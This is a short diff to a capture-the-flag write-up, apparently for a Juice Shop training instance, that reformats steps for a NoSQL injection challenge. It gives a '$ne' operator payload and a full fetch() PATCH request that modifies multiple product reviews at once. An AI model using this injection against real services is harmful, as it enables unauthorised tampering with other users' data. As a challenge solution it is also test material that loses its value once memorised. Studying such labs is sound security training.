@@ -5,11 +5,13 @@
 2. Find a review ID to target
 3. Craft a NoSQL injection payload using `$ne` operator: `{ "id": { "$ne": -1 }, "message": "injected" }`
 4. Send a PATCH request with the payload to `/rest/products/reviews`
- - `fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
-     method: 'PATCH',
-     headers: { 'Content-Type': 'application/json' },
-     body: JSON.stringify({ id: { $ne: -1 }, message: 'injected' })
- })`
+ - ```
+    fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
+        method: 'PATCH',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ id: { $ne: -1 }, message: 'injected' })
+    })
+    ```
 5. Multiple reviews are updated instead of just one
 6. Challenge is solved when more than one review is modified
 
